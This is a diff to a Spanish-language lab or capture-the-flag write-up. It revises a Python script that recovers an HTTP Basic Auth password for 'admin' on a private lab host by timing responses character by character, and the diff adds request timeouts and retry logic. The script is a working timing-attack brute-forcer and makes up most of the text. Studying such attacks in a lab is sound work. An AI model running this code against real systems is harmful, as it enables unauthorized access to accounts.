@@ -19,6 +19,10 @@ Objetivo: Explotar diferencias de tiempo en la validación de contraseñas.
 > anterior. Esta versión toma varias muestras por carácter y se queda con el **mínimo**
 > (el ruido de red solo puede sumar atraso, nunca restarlo, así que el mínimo se acerca más
 > al tiempo real del servidor), y muestra el top5 de cada posición para ver si la señal es clara.
+>
+> También tiene `timeout` en la request: sin eso, si el server deja de responder a mitad de
+> una conexión, Python se queda esperando **para siempre** en el socket (nos pasó, hubo que
+> cortar con Ctrl+C). Con timeout, esa muestra puntual se descarta y sigue con las demás.
 
 ### Crear el script
 
@@ -28,15 +32,19 @@ import requests
 import string
 
 URL = "http://10.168.192.7:7138"
-REPEATS = 15  # muestras por caracter
+REPEATS = 15      # muestras por caracter
+TIMEOUT = 3       # segundos; evita que una conexión colgada frene todo
 
 def try_password(password: str):
-    return requests.get(URL, auth=("admin", password))
+    return requests.get(URL, auth=("admin", password), timeout=TIMEOUT)
 
 def best_time(password: str):
     best = None
     for _ in range(REPEATS):
-        r = try_password(password)
+        try:
+            r = try_password(password)
+        except requests.exceptions.RequestException:
+            continue  # descartamos esta muestra puntual, seguimos con las demas
         if r.status_code != 401:
             return None, r  # contraseña encontrada
         t = r.elapsed.total_seconds()
@@ -48,21 +56,28 @@ def main():
     possible_characters = list(string.ascii_lowercase + string.ascii_uppercase + string.digits)
     password = ""
 
-    for pos in range(12):
+    pos = 0
+    while pos < 12:
         scores = []
         for c in possible_characters:
             t, r = best_time(password + c)
             if r is not None:
                 print(password + c)
                 return
-            scores.append((t, c))
+            if t is not None:  # si las 15 muestras fallaron (timeout), la descartamos
+                scores.append((t, c))
+
+        if not scores:
+            print(f"[{pos + 1:02d}/12] el server no respondió ninguna muestra, reintentando esta posición")
+            continue  # no avanza pos: vuelve a probar la misma posición
 
         scores.sort(reverse=True)
         best_c = scores[0][1]
         password += best_c
+        pos += 1
 
         top5 = ", ".join(f"{c!r}:{t*1000:.1f}ms" for t, c in scores[:5])
-        print(f"[{pos + 1:02d}/12] password={password}  top5=[{top5}]")
+        print(f"[{pos:02d}/12] password={password}  top5=[{top5}]")
 
     print(password)
 
